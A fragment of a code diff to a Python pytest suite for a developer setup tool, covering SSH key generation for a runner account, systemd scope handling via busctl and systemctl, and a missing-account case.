+        assert unit.startswith("devboost-gitkey-") and unit.endswith(f"-{uid}-{pid}.scope")
+        assert unit != iso.SliceScope(FakeExecutor(), iso.lookup("runner")).unit
+    adopted = [c for c in ex.calls if "busctl" in c]
+    killed = [c for c in ex.calls if "systemctl" in c]
+    assert [c[c.index("ssa(sv)a(sa(sv))") + 1] for c in adopted] == units
+    assert all(f"user-{uid}.slice" in c for c in adopted)
+    assert [c[-1] for c in killed] == units
 
 
 def test_an_account_that_does_not_exist_is_reported(
@@ -366,22 +780,10 @@ def test_an_account_that_does_not_exist_is_reported(
         raise KeyError(name)
 
     monkeypatch.setattr(pwd, "getpwnam", no_such)
+    monkeypatch.setattr(gitkey, "_caller_problem", lambda: None)
     bindir = tmp_path / "bin"
     _stub_keygen(bindir)
 
     step, key = _ensure(bindir)
 
-    assert (step.state, key) == ("needed", "")
-
-
-@pytest.mark.skipif(shutil.which("ssh-keygen") is None, reason="no ssh-keygen here")
-def test_a_real_ssh_keygen_key_passes_the_rule(home: Path) -> None:
-    real = shutil.which("ssh-keygen")
-    assert real is not None
-    ctx = Ctx(os=FEDORA, ex=FakeExecutor())
-
-    step, key = gitkey.ensure(ctx, "runner", search=(os.path.dirname(real),))
-
-    assert step.state == "installed"
-    assert key.startswith("ssh-ed25519 ") and key.endswith(" runner@runner")
-    assert stat.S_IMODE((home / ".ssh" / "id_ed25519").stat().st_mode) == 0o600
+    assert (step.state, key, step.fix) == ("needed", "", "")
